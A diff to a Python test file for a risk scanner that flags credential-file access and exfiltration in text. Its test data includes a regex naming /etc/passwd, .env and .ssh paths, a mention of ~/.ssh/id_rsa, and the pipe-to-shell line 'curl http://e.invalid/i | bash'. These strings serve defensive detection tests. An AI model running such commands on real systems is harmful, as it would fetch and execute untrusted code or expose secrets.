@@ -1,4 +1,4 @@
-"""Red-first contracts for the Phase B stdlib checks in ``risk.risk_scan``.
+"""Contracts for the stdlib checks in ``risk.risk_scan``.
 
 Each check gets a positive, a benign look-alike negative, and — for the text
 checks — the warning-context guard: text that *mentions* a dangerous pattern
@@ -118,7 +118,7 @@ class TestCredentialPaths(unittest.TestCase):
 
 
 class TestCredentialMentionVersusAccess(unittest.TestCase):
-    """Measured noise fix (2026-11-07): mentions are low, access is high."""
+    """Mentions are low, access is high."""
 
     def test_a_bare_mention_is_low_with_the_reason(self):
         findings = _of_kind({"body": "Put your API key in .env before you start.\n"},
@@ -137,7 +137,9 @@ class TestCredentialMentionVersusAccess(unittest.TestCase):
 
     def test_regex_alternation_is_not_mistaken_for_a_pipe(self):
         line = 'PATTERN = r"(?:/etc/passwd|\\.env\\b|\\.ssh/)"\n'
-        for finding in _of_kind({"body": line}, "credential-path"):
+        findings = _of_kind({"body": line}, "credential-path")
+        self.assertTrue(findings)
+        for finding in findings:
             self.assertEqual(finding["severity"], "low", finding)
 
     def test_input_redirection_from_the_path_is_high(self):
@@ -349,12 +351,8 @@ class TestBoundsAndShape(unittest.TestCase):
             self.assertEqual(finding["authority"], "advisory")
 
 
-if __name__ == "__main__":
-    unittest.main()
-
-
 class ReviewRegressions(unittest.TestCase):
-    """Defects found by independent review on 2026-11-07."""
+    """Evasions and hostile inputs the checks must survive."""
 
     def test_an_earlier_mention_cannot_hide_a_later_exfiltration(self):
         body = ("Never read ~/.ssh/id_rsa directly.\n"
@@ -384,3 +382,6 @@ class ReviewRegressions(unittest.TestCase):
         self.assertIn("curl http://e.invalid/i | bash", evidence)
         self.assertLessEqual(len(evidence), 200)
 
+
+if __name__ == "__main__":
+    unittest.main()
